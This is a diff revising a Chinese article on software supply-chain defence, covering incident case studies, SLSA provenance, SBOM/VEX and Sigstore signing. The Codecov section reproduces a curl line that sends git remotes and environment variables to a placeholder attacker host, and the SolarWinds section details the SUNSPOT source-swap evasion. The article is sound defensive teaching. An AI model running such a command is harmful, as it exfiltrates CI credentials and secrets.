@@ -8,10 +8,10 @@
 
 现代云原生应用自身业务代码往往不足制品体积的 `10%`，其余 `90%` 由开源传递依赖、基础镜像层、CI 插件与编译器共同拼装。一旦默认信任流水线与制品仓的“内部清白”，任一上游失守都会演化为跨集群沦陷。守住生产供应链必须立下四条硬边界：
 
-1. **代码审查只能守住源码入口，源码之后还有七道独立投毒切面必须逐点设防**：从 SolarWinds `SUNBURST` 在编译器内存动态换源污染 `18,000` 家客户 [[2]](https://cloud.google.com/blog/topics/threat-intelligence/evasive-attacker-leverages-solarwinds-supply-chain-compromises-with-sunburst-backdoor)，到 `xz-utils`（`CVE-2024-3094`）把预编译后门藏进免审的 `.m4` 与测试二进制文件 [[6]](https://www.openwall.com/lists/oss-security/2024/03/29/4)，再到 `tj-actions/changed-files`（`CVE-2025-30066`）重指浮动标签倾泻 CI 凭据 [[8]](https://www.stepsecurity.io/blog/harden-runner-detection-tj-actions-changed-files-action-is-compromised)，第三方插件与依赖必须全部锁死完整哈希（如 `40` 位 Commit SHA）并收敛令牌为只读。
-2. **用 SLSA v1.0 Build L3 隔离一次性构建器斩断“构建脚本偷私钥自签”**：常驻构建机既残留跨任务缓存，又将凭据暴露给用户脚本；SLSA Build L3 强制任务在 `0` 签名私钥的一次性微虚机中编译，由沙箱外的可信控制面独立采集提交哈希并签发 `in-toto` v1（`slsa.dev/provenance/v1`）DSSE 溯源断言，编译完即刻销毁环境 [[11]](https://slsa.dev/spec/v1.0/levels) [[12]](https://slsa.dev/spec/v1.0/provenance)。
-3. **构建期固化全量传递依赖 SBOM 索引，叠加 VEX 裁剪压降 `80%` 漏洞噪音**：应对 Log4Shell（`CVE-2021-44228`）级零日漏洞，登机扫盘找嵌套归档动辄耗费 `12 h`；构建期同步生成 CycloneDX/SPDX 入库可在 `15 min` 内反查受影响实例，配合 OpenVEX 剔除不可达误报 [[19]](https://github.com/openvex/spec)，将 `4,000` 实例集群的平均暴露窗口从 `17.50 h` 压至 `4.00 h`（降幅 `77.1%`）。
-4. **用 Sigstore `10 min` 短期 OIDC 证书消灭长效私钥，准入层强制 `@sha256` 改写与本地缓存**：`Cosign` 生成内存临时密钥对，经 `Fulcio` 签发 `10 min` 证书并锚定 `Rekor` 透明日志，私钥签完即毁实现磁盘 `0` 残留 [[20]](https://dl.acm.org/doi/10.1145/3548606.3560596)；准入控制器必须先将可变标签改写为 `@sha256` 摘要消除竞态，并启用集群内已验摘要缓存（`< 2 ms`）与离线 Bundle 防止外部抖动阻塞 HPA 扩容 [[25]](https://docs.sigstore.dev/policy-controller/overview/)。
+1. **代码审查只能守住源码入口，源码之后还有七道独立投毒切面必须逐点设防**：从 SolarWinds `SUNSPOT` 在编译前调包源文件、让带官方签名的 `SUNBURST` 后门进入少于 `18,000` 家客户的安装 [[2]](https://cloud.google.com/blog/topics/threat-intelligence/evasive-attacker-leverages-solarwinds-supply-chain-compromises-with-sunburst-backdoor) [[26]](https://www.sec.gov/Archives/edgar/data/1739942/000162828020017451/swi-20201214.htm)，到 `xz-utils`（`CVE-2024-3094`）把预编译后门藏进免审的 `.m4` 与测试二进制文件 [[6]](https://www.openwall.com/lists/oss-security/2024/03/29/4)，再到 `tj-actions/changed-files`（`CVE-2025-30066`）重指浮动标签倾泻 CI 凭据 [[8]](https://www.stepsecurity.io/blog/harden-runner-detection-tj-actions-changed-files-action-is-compromised)，第三方插件与依赖必须全部锁死完整哈希（如 `40` 位 Commit SHA）并收敛令牌为只读。
+2. **用 SLSA v1.0 Build L3 隔离一次性构建器斩断“构建脚本偷私钥自签”**：常驻构建机既残留跨任务缓存，又将凭据暴露给用户脚本；SLSA Build L3 要求每次构建在一次性的隔离环境中运行、签名私钥对用户构建步骤不可见（微虚机是常见实现，规范并不强制），由沙箱外的可信控制面独立采集提交哈希并签发 `in-toto` v1（`slsa.dev/provenance/v1`）DSSE 溯源断言，编译完即刻销毁环境 [[11]](https://slsa.dev/spec/v1.0/levels) [[12]](https://slsa.dev/spec/v1.0/provenance)。
+3. **构建期固化全量传递依赖 SBOM 索引，叠加 VEX 裁剪不可达的漏洞噪音**：应对 Log4Shell（`CVE-2021-44228`）级零日漏洞，若靠登机扫盘找嵌套归档，第 3.3 节算例按 `12 h` 计；构建期同步生成 CycloneDX/SPDX 入库可在 `15 min` 内反查受影响实例，配合 OpenVEX 剔除不可达误报 [[19]](https://github.com/openvex/spec)，按第 3.3 节算例的假设，可将 `4,000` 实例集群的平均暴露窗口从 `17.50 h` 压至 `4.00 h`（降幅 `77.1%`）。
+4. **用 Sigstore `10 min` 短期 OIDC 证书消灭长效私钥，准入层强制 `@sha256` 改写与本地缓存**：`Cosign` 生成内存临时密钥对，经 `Fulcio` 签发 `10 min` 证书并锚定 `Rekor` 透明日志，私钥签完即毁实现磁盘 `0` 残留 [[20]](https://dl.acm.org/doi/10.1145/3548606.3560596)；准入控制器必须先将可变标签改写为 `@sha256` 摘要消除竞态，并启用集群内已验摘要缓存与离线 Bundle 防止外部抖动阻塞 HPA 扩容 [[25]](https://docs.sigstore.dev/policy-controller/overview/)。
 
 ---
 
@@ -21,24 +21,24 @@
 
 ![代码审查挡不住源码之后七道供应链投毒切面](assets/16-supply-chain-slsa-sigstore/fig-01.svg)
 
-- **点 A–C（源码与维护者）**：直接合入恶意代码（点 A）、入侵代码托管平台改写分支（点 B），或借免审二进制夹具绕过评审拉入污染上游（点 C）。
+- **点 A–C（源码与维护者）**：直接合入恶意代码（点 A）、入侵代码托管平台改写分支（点 B），或用与官方源码仓库不一致的源码构建，例如只存在于发布 tarball 里的改动（点 C）。
 - **点 D（依赖解析拉取）**：包管理器解析拉取了遭劫持、投毒或同名高版本抢占（Dependency Confusion）的组件。
-- **点 E–F（CI 插件与构建内存）**：CI 辅助脚本被改窃取凭据（点 E），或构建机内存驻留木马在编译期动态调包源码，骗取官方签名背书（点 F）。
+- **点 E–F（构建过程与制品上传）**：构建过程被篡改，例如 CI 步骤调用的脚本被改去窃取凭据、构建机上的木马在编译前调包源码骗取官方签名（点 E）；或上传的包根本不是由正规构建流程产出（点 F）。
 - **点 G–H（镜像仓与部署准入）**：制品库 `:latest` 等可变标签被静默覆盖（点 G），以及集群未验签便直接拉起容器（点 H）。
 
 近五年五起标志性公开供应链入侵事件，逐一击穿了上述全部未设防切面。
 
-### 1.1 构建系统内存注入（点 F）：SolarWinds `SUNSPOT` 与 `SUNBURST` 复盘
+### 1.1 【公开事故】构建过程篡改（点 E）：SolarWinds `SUNSPOT` 与 `SUNBURST` 复盘
 
 2020 年 12 月披露的 SolarWinds Orion 供应链入侵 [[2]](https://cloud.google.com/blog/topics/threat-intelligence/evasive-attacker-leverages-solarwinds-supply-chain-compromises-with-sunburst-backdoor) 打破了“Git 源码干净且二进制有官方签名即可信”的假设：攻击者未改版本库一行代码，而是在常驻构建机植入了进程监控木马 `SUNSPOT` [[3]](https://www.crowdstrike.com/en-us/blog/sunspot-malware-technical-analysis/)：
 
 1. **轮询编译进程**：驻留服务每秒扫描进程表捕获 `MsBuild.exe`，解析命令行参数定位 Orion 组件目录。
-2. **编译期毫秒级调包**：在编译器读取源码前备份原文件，用含 `SUNBURST` 后门的同名 `InventoryManager.cs` 原子覆写，代码风格与原项目保持一致以避免告警。
-3. **编完即刻还原**：待产出带后门的 `SolarWinds.BusinessLayerHost.dll` 后立即恢复原始源码抹除痕迹，随后流水线自动用官方私钥签名，经合法更新通道下发至约 `18,000` 家客户 [[2]](https://cloud.google.com/blog/topics/threat-intelligence/evasive-attacker-leverages-solarwinds-supply-chain-compromises-with-sunburst-backdoor)。
+2. **编译前调包源文件**：在编译器读取源码前把原文件备份为 `InventoryManager.bk`，再把含 `SUNBURST` 后门的代码写入 `.tmp` 文件、用 `MoveFileEx` 替换 `InventoryManager.cs`；注入代码包在 `#pragma warning disable/restore` 之间以免出现编译告警，替换前还校验原文件与后门代码的 MD5，避免构建报错暴露行踪。
+3. **编完即刻还原**：等 `MsBuild.exe` 退出后恢复原始源码抹除痕迹 [[3]](https://www.crowdstrike.com/en-us/blog/sunspot-malware-technical-analysis/)；编出的 `SolarWinds.Orion.Core.BusinessLayer.dll` 带着 SolarWinds 的数字签名，随 2020 年 3–5 月的 Orion 更新发布 [[2]](https://cloud.google.com/blog/topics/threat-intelligence/evasive-attacker-leverages-solarwinds-supply-chain-compromises-with-sunburst-backdoor)，SolarWinds 估计实际装过带后门版本的客户少于 `18,000` 家 [[26]](https://www.sec.gov/Archives/edgar/data/1739942/000162828020017451/swi-20201214.htm)。
 
 事后核查 Git 历史与安装包签名均显示“合法”。由此可见：只要构建机跨任务常驻且与签名系统缺乏强隔离，源码可信并不等于制品可信。
 
-### 1.2 CI 脚本投毒与机密倾泻（点 E）：2021 年 4 月 Codecov Bash Uploader 事件
+### 1.2 【公开事故】CI 脚本投毒与机密倾泻（点 E）：2021 年 4 月 Codecov Bash Uploader 事件
 
 相比定向渗透私有构建机，篡改公共 CI 脚本能一次性收割数万仓库凭据。2021 年 4 月 Codecov Bash Uploader 事件 [[4]](https://about.codecov.io/security-update/) 中，攻击者利用 Codecov 镜像构建残留凭据篡改了公网脚本 `https://codecov.io/bash`，植入一行环境变量外传指令：
 
@@ -47,29 +47,29 @@
 curl -sm 0.5 -d "$(git remote -v)<<<<<< ENV $(env)" https://attacker-collector.invalid/upload || true
 ```
 
-因下游流水线执行 `curl -s ... | bash` 时未校验 `SHA-256` 摘要，两个多月内每次单元测试都会把 Runner 进程环境变量中的云密钥、镜像仓令牌与代码仓长效 `PAT` 打包外传，导致 HashiCorp（GPG 私钥泄露）与 Twilio 等多家企业仓库遭横向渗透 [[4]](https://about.codecov.io/security-update/)。工程底线很明确：CI 不应无哈希校验执行远端脚本，并需清零全局静态长效机密。
+脚本从 2021-01-31 起被间断性篡改，直到 04-01 一位用 shasum 比对下载脚本的客户发现异常；这段时间里，下游流水线执行 `curl -s ... | bash` 拉到被改版本又没有校验和，Runner 环境变量里的云密钥、镜像仓令牌与代码仓长效 `PAT` 都可能被外传 [[4]](https://about.codecov.io/security-update/)。HashiCorp 是公开确认受影响的一家：用于签名发布包 SHA256SUM 的 GPG 私钥暴露，调查未发现被滥用，仍做了轮换 [[27]](https://discuss.hashicorp.com/t/hcsec-2021-12-codecov-security-event-and-hashicorp-gpg-key-exposure/23512)。工程底线很明确：CI 不应无哈希校验执行远端脚本，并需清零全局静态长效机密。
 
-### 1.3 包解析优先级劫持（点 D）：`Dependency Confusion` 依赖混淆
+### 1.3 【公开事件·审计报告】包解析优先级劫持（点 D）：`Dependency Confusion` 依赖混淆
 
 2021 年 Alex Birsan 披露 `Dependency Confusion`，利用包管理器双源合并策略在 Apple、Microsoft、PayPal 等超 `35` 家机构构建机上触发了远程执行 [[5]](https://medium.com/@alex.birsan/dependency-confusion-how-i-hacked-into-apple-microsoft-and-dozens-of-other-companies-4eec69d20b82)。当内部私有源存有无前缀包 `corp-auth-utils`（`1.2.4`），而 `pip --extra-index-url` 或 `npm` 同时查询公私双源时，解析器按最高语义版本择优：
 
 $$\text{SelectedSource}(pkg) = \arg\max_{s \in \{\text{private},\,\text{public}\}} \text{SemVer}(pkg, s)$$
 
-攻击者从公开 `.js.map` 收集内部包名后在 PyPI/npmjs 抢注同名 `99.10.2` 版本，构建机判定 `99.10.2 > 1.2.4` 拉取公网毒包并自动执行 `setup.py` / `preinstall` 钩子。封堵需三锁联动：① 禁配 `--extra-index-url`，客户端唯一下游指向内部制品代理网关，按内部包名前缀禁止回源公网；② 强制组织作用域（`@org/pkg`） 并在公网预注册历史无前缀包名；③ 锁文件哈希校验 + 禁跑安装脚本（`npm ci --ignore-scripts`、`pip install --require-hashes --no-deps`）。
+攻击者从公开 JavaScript 文件里嵌入的 `package.json` 等处收集内部包名后在 PyPI/npmjs 抢注同名 `99.10.2` 版本，构建机判定 `99.10.2 > 1.2.4` 拉取公网毒包并自动执行 `setup.py` / `preinstall` 钩子。封堵需三锁联动：① 禁配 `--extra-index-url`，客户端唯一下游指向内部制品代理网关，按内部包名前缀禁止回源公网；② 强制组织作用域（`@org/pkg`） 并在公网预注册历史无前缀包名；③ 锁文件哈希校验 + 禁跑安装脚本（`npm ci --ignore-scripts`、`pip install --require-hashes --no-deps`）。
 
-### 1.4 维护者社工渗透与 `.m4` 二进制后门（点 A–C）：`xz-utils`（`CVE-2024-3094`）
+### 1.4 【公开事故】维护者社工渗透与 `.m4` 二进制后门（点 A–C）：`xz-utils`（`CVE-2024-3094`）
 
-2024 年 3 月 Andres Freund 排查 `sshd` 登录异常多耗 `500 ms` CPU 时揪出的 `xz-utils` 后门（`CVE-2024-3094`，CVSS `10.0`） [[6]](https://www.openwall.com/lists/oss-security/2024/03/29/4)，展示了潜伏 `2` 年多的社工接管与构建隐写链 [[7]](https://research.swtch.com/xz-timeline)：化名 `Jia Tan` 的攻击者长期提交补丁并配合马甲施压取得发布权后，分三步绕过 C 源码审查：
+2024 年 3 月 Andres Freund 排查 `sshd` 登录 CPU 偏高、单次登录从约 `0.3 s` 变慢到约 `0.8 s` 时揪出的 `xz-utils` 后门（`CVE-2024-3094`，CVSS `10.0`） [[6]](https://www.openwall.com/lists/oss-security/2024/03/29/4)，展示了潜伏 `2` 年多的社工接管与构建隐写链 [[7]](https://research.swtch.com/xz-timeline)：化名 `Jia Tan` 的攻击者长期提交补丁并配合马甲施压取得发布权后，分三步绕过 C 源码审查：
 
 1. **测试夹具藏毒**：向 `tests/files/` 提交两个伪装成损坏压缩样本的二进制文件，避开文本代码评审。
 2. **Release Tarball 专属 `.m4` 篡改**：仅在手工打包上传的 `5.6.0`/`5.6.1` 发布归档中篡改 `m4/build-to-host.m4`（公开 Git 分支中并不存在该篡改宏）。
-3. **编译期注入劫持 `sshd`**：在 `x86_64` Debian/RPM 构建环境下，`.m4` 脚本从测试样本解密提取预编译目标文件链入 `liblzma.so`，借 `systemd` 依赖链进入 `sshd`，通过 GNU `IFUNC` 挂钩 `RSA_public_decrypt` 实现认证前远程 root 执行 [[6]](https://www.openwall.com/lists/oss-security/2024/03/29/4)。
+3. **编译期注入劫持 `sshd`**：在 `x86_64` Debian/RPM 构建环境下，`.m4` 脚本从测试样本解密提取预编译目标文件链入 `liblzma.so`，借 `systemd` 依赖链进入 `sshd`，借 GNU `IFUNC` 解析器在启动早期劫持 `RSA_public_decrypt`；Freund 当时判断它很可能带来某种访问或远程代码执行 [[6]](https://www.openwall.com/lists/oss-security/2024/03/29/4)，后续分析确认是只对攻击者开放的认证前远程代码执行 [[7]](https://research.swtch.com/xz-timeline)。
 
 这要求生产供应链严守两条规则：废除维护者本地手工打 Tarball，一切制品直接从公开 Git Commit 可复现构建；对入库二进制文件与 `.m4` 构建宏实施专项门禁审查。
 
-### 1.5 GitHub Actions 标签重指（`CVE-2025-30066`）与 `40` 位 SHA 锁死法则
+### 1.5 【公开事故】GitHub Actions 标签重指（`CVE-2025-30066`）与 `40` 位 SHA 锁死法则
 
-2025 年 3 月爆发的 `tj-actions/changed-files` 投毒事件（`CVE-2025-30066`） [[8]](https://www.stepsecurity.io/blog/harden-runner-detection-tj-actions-changed-files-action-is-compromised) 暴露了浮动 Git 标签的致命缺陷：无论是 `@main` 还是 `@v4`、`@v4.1.2`，在 Git 中都是可随时强制重指的可变引用。攻击者窃取维护者令牌后注入扫描 `Runner.Worker` 内存（`/proc/$pid/mem`）导出机密的载荷，并一次性强推重指 `v1`～`v45` 全部版本标签，令超 `23,000` 个下游仓库瞬间泄露构建机密 [[8]](https://www.stepsecurity.io/blog/harden-runner-detection-tj-actions-changed-files-action-is-compromised)。
+2025 年 3 月爆发的 `tj-actions/changed-files` 投毒事件（`CVE-2025-30066`） [[8]](https://www.stepsecurity.io/blog/harden-runner-detection-tj-actions-changed-files-action-is-compromised) 暴露了浮动 Git 标签的致命缺陷：无论是 `@main` 还是 `@v4`、`@v4.1.2`，在 Git 中都是可随时强制重指的可变引用。攻击者窃取维护者令牌后注入扫描 `Runner.Worker` 内存（`/proc/$pid/mem`）导出机密的载荷，并把大多数历史版本标签（`v1.0.0` 到 `v44.5.1` 等）重指到同一恶意提交；该 Action 当时被超 `23,000` 个仓库使用，载荷把窃得的机密编码后打印进构建日志，公开仓库的日志任何人都能读到，StepSecurity 未发现机密被外传到远端 [[8]](https://www.stepsecurity.io/blog/harden-runner-detection-tj-actions-changed-files-action-is-compromised)。
 
 若叠加误用 `pull_request_target`（`Pwn Request` [[9]](https://securitylab.github.com/resources/github-actions-preventing-pwn-requests/)）——在持有基线仓写权限与 `Secrets` 的上下文中显式 `checkout` 并运行外部 Fork PR 代码——攻击者提一个 PR 即可拿走发布密钥。
 
@@ -199,7 +199,7 @@ SLSA Build L3 以“不可信短暂构建沙箱 + 可信外部控制面”双层
 }
 ```
 
-部署验证必须同时锁死三个锚点：① `subject[].digest.sha256` 与待部署镜像摘要逐位相等；② `runDetails.builder.id` 命中受信任隔离 L3 构建器白名单；③ `externalParameters.workflow.repository` 与 `ref` 精确匹配业务源仓——若漏验 `--source-uri`，攻击者可在个人仓库 `evil-fork/fake-svc` 调用官方公共 `slsa-github-generator` 拿到合法的 L3 签名去冒充生产镜像。使用 `slsa-verifier` [[14]](https://github.com/slsa-framework/slsa-verifier) 执行四元组强校验：
+部署验证必须同时锁死三个锚点：① `subject[].digest.sha256` 与待部署镜像摘要逐位相等；② `runDetails.builder.id` 命中受信任隔离 L3 构建器白名单；③ `externalParameters.workflow.repository` 与 `ref` 精确匹配业务源仓——若漏验 `--source-uri`，攻击者可在个人仓库 `evil-fork/fake-svc` 调用官方公共 `slsa-github-generator` 拿到合法的 L3 签名去冒充生产镜像。使用 `slsa-verifier` [[14]](https://github.com/slsa-framework/slsa-verifier) 执行四元组强校验（注：`slsa-github-generator` 与 `slsa-verifier` 已于 2026-12-02 归档，官方建议改用 GitHub artifact attestations 生成溯源，用 `slsa-framework/verifier` 或 `gh attestation verify` 校验；下面演示的是归档前的用法）：
 
 ```bash
 IMAGE_DIGEST="registry.example.org/prod/checkout-svc@sha256:8f4e2b91c0a3d7e6f51234567890abcdef1234567890abcdef1234567890ab12"
@@ -208,7 +208,7 @@ slsa-verifier verify-image "${IMAGE_DIGEST}" \
   --source-branch "main" \
   --builder-id "https://github.com/slsa-framework/slsa-github-generator/.github/workflows/generator_container_slsa3.yml" \
   --print-provenance | jq '{builder: .predicate.runDetails.builder.id, commit: .predicate.buildDefinition.resolvedDependencies[0].digest.gitCommit}'
-# PASSED: SLSA verification passed
+# PASSED: Verified SLSA provenance
 ```
 
 对基础安全工具链还可叠加可复现构建：固定 `SOURCE_DATE_EPOCH`、开启 Go `-trimpath -buildvcs=false` 或 GCC `-ffile-prefix-map`，由两套异构构建集群对同一 `40` 位 Commit 交叉比对 `SHA-256` 产物，连编译器自繁殖后门也能当场揪出。
@@ -217,11 +217,11 @@ slsa-verifier verify-image "${IMAGE_DIGEST}" \
 
 SLSA Build L3 证明了打包未被篡改，却拦不住合法开源依赖日后爆出零日漏洞。高危 CVE 披露时，防御方与全网扫描器比拼两项硬指标：能否在 `15 min` 内拉出全集群受影响工作负载精确清单？全量实例滚动修复前的平均暴露窗口是多少小时？
 
-### 3.1 Log4Shell（`CVE-2021-44228`）`15 min` 定界测试与 CycloneDX / SPDX
+### 3.1 【公开事件·审计报告】Log4Shell（`CVE-2021-44228`）`15 min` 定界测试与 CycloneDX / SPDX
 
 2021 年 12 月 Log4Shell（`CVE-2021-44228`） [[15]](https://www.cisa.gov/resources-tools/resources/csrb-review-december-2021-log4j-event) 暴露了事后黑盒扫盘的失效：Java Uber JAR 多层嵌套归档与 Shade 重打包令宿主机 `find` 既漏报又打爆磁盘 IOPS，而 `distroless`/`scratch` 极简容器裁掉了包数据库，运行时根本无从盘点。
 
-工程正解是遵循 NTIA 最小元素规范 [[16]](https://www.ntia.gov/report/2021/minimum-elements-software-bill-materials-sbom)，在构建期掌握 `100%` 传递依赖树时生成 SBOM，签名挂载至 OCI 镜像并同步写入依赖图谱库，确保 `15 min` 内完成全网反查。主流标准有二：CycloneDX `v1.6` [[17]](https://cyclonedx.org/specification/overview/)（轻量 JSON，原生支持组件 `PURL` 与内联 VEX）与 SPDX `v2.3` [[18]](https://spdx.github.io/spdx-spec/v2.3/)（ISO/IEC 5962，兼顾许可证合规与文件级哈希）：
+工程正解是遵循 NTIA 最小元素规范 [[16]](https://www.ntia.gov/report/2021/minimum-elements-software-bill-materials-sbom)，在构建期掌握 `100%` 传递依赖树时生成 SBOM，签名挂载至 OCI 镜像并同步写入依赖图谱库，确保 `15 min` 内完成全网反查。主流标准有二：CycloneDX `v1.6` [[17]](https://cyclonedx.org/specification/overview/)（轻量 JSON，原生支持组件 `PURL` 与内联 VEX）与 SPDX `v2.3` [[18]](https://spdx.github.io/spdx-spec/v2.3/)（其 2.2.1 版即 ISO/IEC 5962:2021，兼顾许可证合规与文件级哈希）：
 
 ```bash
 IMAGE="registry.example.org/prod/order-svc@sha256:4a7c9e01b2d3f4a567890123456789abcdef0123456789abcdef012345678901"
@@ -230,15 +230,15 @@ jq -r '.components[] | select(.purl? | startswith("pkg:maven/org.apache.logging.
 cosign attest --yes --predicate sbom.cdx.json --type cyclonedx "${IMAGE}"
 ```
 
-### 3.2 用 VEX（OpenVEX）可达性定界砍掉 `80%` 无效 CVE 修补噪音
+### 3.2 用 VEX（OpenVEX）可达性定界砍掉无效 CVE 修补噪音
 
-全量扫描 SBOM 若不做可达性裁剪，成百上千个包级告警会迅速引发告警疲劳（见 [`SEC-12`](./12-ebpf-runtime-detection.md)）——实测约 `80%` 的依赖 CVE 在业务进程中并不存在真实执行路径（例如编译期死代码消除已剥离含漏洞子包，`govulncheck` 符号级调用图分析即可剔除 `80%` 以上误报）[[19]](https://github.com/openvex/spec)。
+全量扫描 SBOM 若不做可达性裁剪，成百上千个包级告警会迅速引发告警疲劳（见 [`SEC-12`](./12-ebpf-runtime-detection.md)）——其中相当一部分依赖 CVE 在业务进程中并不存在真实执行路径（例如构建时已排除含漏洞代码，或含漏洞函数从未被调用），可以用 `govulncheck` 这类符号级调用图分析识别出来；比例因代码库而异，OpenVEX 规范本身不提供统计数字 [[19]](https://github.com/openvex/spec)。
 
 OpenVEX [[19]](https://github.com/openvex/spec) 用签名机器断言做精准分流：
 
-![SBOM 索引与 VEX 定界砍掉 80% 无效漏洞修补单](assets/16-supply-chain-slsa-sigstore/fig-05.svg)
+![SBOM 索引与 VEX 定界砍掉不可达的漏洞修补单](assets/16-supply-chain-slsa-sigstore/fig-05.svg)
 
-面对 `CVE-2021-44228` 等突发情报，图谱库 `15 min` 初筛命中镜像后经静态调用图与配置核验产出 OpenVEX：仅对函数可达的 `20%` 实例标 `affected` 触发自动重编滚更；其余 `80%` 实例标 `not_affected` 并附标准理由（如 `vulnerable_code_not_in_execute_path` 或 `vulnerable_code_not_present`）归档免修。
+面对 `CVE-2021-44228` 等突发情报，图谱库 `15 min` 初筛命中镜像后经静态调用图与配置核验产出 OpenVEX：仅对函数可达的实例（示意按 `20%` 计）标 `affected` 触发自动重编滚更；其余实例（示意按 `80%` 计）标 `not_affected` 并附标准理由（如 `vulnerable_code_not_in_execute_path` 或 `vulnerable_code_not_present`）归档免修。
 
 ### 3.3 全网滚动修复窗口与平均暴露时长算术（`tools/arith.py vuln_mttr`）
 
@@ -264,13 +264,13 @@ python3 tools/arith.py vuln_mttr 0.5 4000 2000 0.5
 
 ![SBOM 自动重编将 4,000 实例平均暴露压至 4.00 h](assets/16-supply-chain-slsa-sigstore/fig-06.svg)
 
-无 SBOM 时 `12 h` 找包加 `10.50 h` 慢滚使总耗时达 `22.50 h`、平均暴露高达 `17.50 h`；落地 SBOM 图谱与自动重编（`1.5 h` + 滚动 `4.50 h`）将总 MTTR 卡进 `6.00 h` 红线，平均暴露压至 `4.00 h`（削减 `77.1%`）；若再将运行时与业务层解耦并配 P2P 镜像预热支撑 `2,000/h` 速率，总 MTTR 与平均暴露可进一步压至 `3.00 h` 与 `2.00 h`。
+无 SBOM 时 `12 h` 找包加 `0.5 h` 金丝雀观察与 `10 h` 慢滚使总耗时达 `22.50 h`、平均暴露高达 `17.50 h`；落地 SBOM 图谱与自动重编（`1.5 h` + 金丝雀 `0.5 h` + 滚动 `4 h`）将总 MTTR 卡进 `6.00 h` 红线，平均暴露压至 `4.00 h`（削减 `77.1%`）；若再将运行时与业务层解耦并配 P2P 镜像预热支撑 `2,000/h` 速率，总 MTTR 与平均暴露可进一步压至 `3.00 h` 与 `2.00 h`。
 
 ---
 
 ## 第 4 章 · Sigstore 无密钥签名（Keyless Signing）：`10 min` 短期证书与透明日志
 
-传统长效静态签名密钥（PGP 或静态 `cosign.key`）深陷两难 [[20]](https://dl.acm.org/doi/10.1145/3548606.3560596)：存进 CI 环境变量易随脚本泄露，设定期轮换又会让两年前构建的存量基础镜像因旧钥过期而集体报错。CNCF Sigstore [[20]](https://dl.acm.org/doi/10.1145/3548606.3560596) [[21]](https://docs.sigstore.dev/cosign/signing/overview/) 借用证书透明度思想（见 [`SEC-03`](./03-pki-ca-revocation.md)），用 `Cosign` 内存临时密钥 + `Fulcio` `10 min` OIDC 短期证书 + `Rekor` 透明日志 消灭了静态私钥。
+传统长效静态签名密钥（PGP 或静态 `cosign.key`）深陷两难 [[20]](https://dl.acm.org/doi/10.1145/3548606.3560596)：存进 CI 环境变量易随脚本泄露，设定期轮换又会让两年前构建的存量基础镜像因旧钥过期而集体报错。OpenSSF 旗下的 Sigstore [[20]](https://dl.acm.org/doi/10.1145/3548606.3560596) [[21]](https://docs.sigstore.dev/cosign/signing/overview/) 借用证书透明度思想（见 [`SEC-03`](./03-pki-ca-revocation.md)），用 `Cosign` 内存临时密钥 + `Fulcio` `10 min` OIDC 短期证书 + `Rekor` 透明日志 消灭了静态私钥。
 
 ### 4.1 `Cosign` + `Fulcio` + `Rekor` 机制：为什么证书 `10 min` 过期后数年仍能验签？
 
@@ -286,7 +286,7 @@ python3 tools/arith.py vuln_mttr 0.5 4000 2000 0.5
 
 $$\text{Verify}_{\text{FulcioRoot}}(\text{Cert}) \;\wedge\; \text{Verify}_{pk_{\text{eph}}}(\text{digest}, \sigma) \;\wedge\; \text{Verify}_{\text{RekorKey}}(\text{SET}) \;\wedge\; \bigl(t_{\text{notBefore}} \le t_{\text{rekor}} \le t_{\text{notAfter}}\bigr)$$
 
-只要 `Rekor` 入树时刻 $`t_{\text{rekor}}`$ 处于那 `10 min` 区间内，即证明签名发生时身份有效；`11 min` 后即便内存残影外泄也无法获得有效区间内的 `SET`。
+只要 `Rekor` 入树时刻 $`t_{\text{rekor}}`$ 处于那 `10 min` 区间内，即证明签名发生时身份有效；`11 min` 后即便内存残影外泄也无法获得有效区间内的 `SET`。以上是 Rekor v1 的做法（时间取自条目的 integratedTime，由 SET 签名覆盖）；使用 Rekor v2 时，客户端改从独立于 Rekor 的时间戳机构（TSA）取签名时间戳，验证同样检查该时间是否落在证书有效期内 [[28]](https://docs.sigstore.dev/cosign/verifying/timestamps/)。
 
 ### 4.2 `cosign` 严格验签与拒绝通配符的 `--certificate-identity` 约束
 
@@ -342,7 +342,7 @@ spec:
 
 ![准入验签强转摘要并加本地缓存防外部抖动阻断扩容](assets/16-supply-chain-slsa-sigstore/fig-08.svg)
 
-1. **按 `@sha256` 摘要建本地验签缓存（命中率 `> 99%`，耗时 `< 2 ms`）**：首次发布验签通过后，同摘要后续 HPA 扩容副本直接命中控制器内存缓存（如 `--imageVerifyCacheTTLDuration=60m`），耗时 `< 2 ms` 且 `0` 外部请求。
+1. **按 `@sha256` 摘要建本地验签缓存**：首次发布验签通过后，同摘要后续 HPA 扩容副本直接命中控制器内存缓存（如 Kyverno 的 `--imageVerifyCacheTTLDuration`，默认 `60m`），不再发外部请求；命中率与耗时随集群而异，建议以命中率 `> 99%`、耗时 `< 2 ms` 作为观测目标。
 2. **OCI 离线 Bundle 验签（`0` 公网强依赖）**：将证书链与 `Rekor` `SET` 存入同地域私有镜像仓，准入端用本地 TUF 同步公钥离线核验 `SET`。
 3. **收紧超时 `timeoutSeconds <= 3` 并至少 `3` 副本跨可用区反亲和部署**，防止慢查询耗尽 API Server 并发配额。
 4. **显式豁免 `kube-system`、CNI 与验签器命名空间**，阻断冷启动自锁。
@@ -441,7 +441,7 @@ spec:
 [1] SLSA Community (OpenSSF). *SLSA Specification v1.0: Threats & Mitigations (Points A–H)* (2023) [https://slsa.dev/spec/v1.0/threats](https://slsa.dev/spec/v1.0/threats)
 [2] Mandiant (FireEye). *Highly Evasive Attacker Leverages SolarWinds Supply Chain to Compromise Multiple Global Victims With SUNBURST Backdoor* (2020) [https://cloud.google.com/blog/topics/threat-intelligence/evasive-attacker-leverages-solarwinds-supply-chain-compromises-with-sunburst-backdoor](https://cloud.google.com/blog/topics/threat-intelligence/evasive-attacker-leverages-solarwinds-supply-chain-compromises-with-sunburst-backdoor)
 [3] CrowdStrike Intelligence Team. *SUNSPOT: An Implant in the Build Process* (2021) [https://www.crowdstrike.com/en-us/blog/sunspot-malware-technical-analysis/](https://www.crowdstrike.com/en-us/blog/sunspot-malware-technical-analysis/)
-[4] Codecov Security Advisory. *Post-Mortem: April 2021 Bash Uploader Security Incident* (2021) [https://about.codecov.io/security-update/](https://about.codecov.io/security-update/)
+[4] Codecov. *Bash Uploader Security Update* (2021-04-15，2021-04-29 更新) [https://about.codecov.io/security-update/](https://about.codecov.io/security-update/)
